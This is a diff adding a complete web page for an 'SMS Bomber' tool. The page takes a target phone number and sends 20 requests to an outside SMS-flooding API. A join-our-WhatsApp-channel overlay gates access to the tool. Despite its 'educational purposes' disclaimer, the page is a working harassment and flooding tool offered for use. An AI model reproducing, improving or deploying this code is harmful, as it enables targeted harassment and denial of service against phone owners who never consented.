@@ -1,0 +1,189 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<title>Ali Sheir - SMS Bomber</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@500&display=swap');
+
+body {
+  font-family: 'Orbitron', sans-serif;
+  background: linear-gradient(-45deg, #0f0c29, #302b63, #24243e, #1b2735);
+  background-size: 400% 400%;
+  animation: gradientBG 10s ease infinite;
+  color: white;
+  text-align: center;
+  margin: 0;
+  padding: 20px;
+  min-height: 100vh;
+}
+
+@keyframes gradientBG {
+  0% {background-position: 0% 50%;}
+  50% {background-position: 100% 50%;}
+  100% {background-position: 0% 50%;}
+}
+
+h1 {
+  font-size: 32px;
+  color: #00f7ff;
+  text-shadow: 0 0 10px #00f7ff, 0 0 20px #00f7ff, 0 0 30px cyan;
+  margin-bottom: 5px;
+}
+
+p {
+  color: #ccc;
+}
+
+.note {
+  font-size: 12px;
+  color: #bbb;
+  margin-bottom: 15px;
+}
+
+input {
+  padding: 10px;
+  width: 90%;
+  max-width: 260px;
+  border-radius: 8px;
+  border: none;
+  outline: none;
+  text-align: center;
+  font-size: 16px;
+  background: rgba(255,255,255,0.1);
+  color: white;
+  margin-top: 10px;
+  box-shadow: 0 0 5px #00f7ff;
+}
+
+.btn {
+  padding: 12px 25px;
+  border: none;
+  border-radius: 50px;
+  background: linear-gradient(90deg, #ff0057, #ff7b00);
+  color: white;
+  font-size: 16px;
+  font-weight: bold;
+  cursor: pointer;
+  margin-top: 15px;
+  transition: 0.3s;
+  box-shadow: 0 5px 20px rgba(255,0,87,0.7);
+}
+
+.btn:hover {
+  transform: scale(1.05);
+  box-shadow: 0 8px 25px rgba(255,0,87,1);
+}
+
+#result {
+  margin-top: 20px;
+  background: rgba(0,0,0,0.5);
+  padding: 12px;
+  border-radius: 8px;
+  font-size: 14px;
+  box-shadow: inset 0 0 10px #00f7ff;
+  white-space: pre-wrap;
+}
+
+.nav a {
+  display: inline-block;
+  background: linear-gradient(90deg, #00c6ff, #0072ff);
+  padding: 10px 18px;
+  margin: 5px;
+  border-radius: 50px;
+  color: white;
+  text-decoration: none;
+  font-weight: bold;
+  box-shadow: 0 0 10px rgba(0,114,255,0.7);
+  transition: 0.3s;
+}
+
+.nav a:hover {
+  transform: scale(1.05);
+  box-shadow: 0 0 15px rgba(0,114,255,1);
+}
+
+/* Fullscreen overlay for join page */
+#join-overlay {
+  position: fixed;
+  top: 0; left: 0;
+  width: 100%; height: 100%;
+  background: linear-gradient(-45deg, #0f0c29, #302b63, #24243e, #1b2735);
+  display: flex;
+  flex-direction: column;
+  justify-content: center;
+  align-items: center;
+  z-index: 9999;
+  padding: 20px;
+  text-align: center;
+}
+</style>
+</head>
+<body>
+
+<!-- Fullscreen Join Page -->
+<div id="join-overlay">
+  <h1>⚡ First Join Our Group ⚡</h1>
+  <p class="note">Then you can use the website</p>
+  <button class="btn" onclick="joinNow()">📌 Join Now</button>
+</div>
+
+<!-- Main Website -->
+<div id="main-content" style="display:none;">
+  <h1>💣 Ali Sheir - SMS Bomber 💣</h1>
+  <div class="note">شرقپور والے 🔥</div>
+  <div class="note">This website is only for educational purposes</div>
+
+  <!-- Join Buttons in Main Page -->
+  <div class="nav">
+    <a href="https://whatsapp.com/channel/0029Vb5eChqJf05hx7y4oU1E" target="_blank">📌 Join Group</a>
+    <a href="https://whatsapp.com/channel/0029Vb5eChqJf05hx7y4oU1E" target="_blank">📢 Join Channel</a>
+  </div>
+
+  <p>Enter target number (format: 92302***)</p>
+  <input type="text" id="number" placeholder="92302***">
+  <br>
+  <button class="btn" onclick="sendSMS()">🚀 Start Bombing</button>
+  <div id="result"></div>
+</div>
+
+<script>
+// Check if already joined before
+if (localStorage.getItem("joined") === "yes") {
+    document.getElementById("join-overlay").style.display = "none";
+    document.getElementById("main-content").style.display = "block";
+}
+
+function joinNow() {
+    localStorage.setItem("joined", "yes");
+    window.open("https://whatsapp.com/channel/0029Vb5eChqJf05hx7y4oU1E", "_blank");
+    document.getElementById("join-overlay").style.display = "none";
+    document.getElementById("main-content").style.display = "block";
+}
+
+function sendSMS() {
+    const num = document.getElementById("number").value.trim();
+    if (!num) {
+        alert("Please enter a number!");
+        return;
+    }
+    document.getElementById("result").innerHTML = "🚀 Sending 20 SMS...";
+
+    let sent = 0;
+    for (let i = 0; i < 20; i++) {
+        fetch(`https://shadowscriptz.xyz/shadowapisv4/smsbomberapi.php?number=${num}`)
+            .then(res => res.text())
+            .then(data => {
+                sent++;
+                document.getElementById("result").innerHTML = `✅ Sent ${sent}/20 SMS`;
+            })
+            .catch(err => {
+                document.getElementById("result").innerHTML += "\n❌ Error: " + err;
+            });
+    }
+}
+</script>
+
+</body>
+</html>
